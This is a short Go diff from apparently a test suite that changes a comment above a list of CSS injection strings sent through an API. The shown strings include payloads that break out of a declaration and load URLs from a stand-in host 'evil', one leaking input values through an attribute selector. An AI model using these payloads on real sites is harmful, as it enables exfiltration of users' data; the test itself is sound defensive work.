@@ -291,8 +291,7 @@ func (e *env) mcpCreate(tok, suffix string, input map[string]any) (string, bool)
 	return call("run", map[string]any{"href": href, "control": "create", "input": input})
 }
 
-// The five forms of CSS injection of the adversary's round, and the one that ends a declaration; the same values the unit tests of the
-// grammar use, now through the API.
+// The five forms of CSS injection, and the one that ends a declaration; the same values the unit tests of the grammar use, now through the API.
 var injections = []string{
 	`};input[value^="s"]{background-image:url(http://evil/leak-s)}`,
 	`};@import url(http://evil/x.css)`,
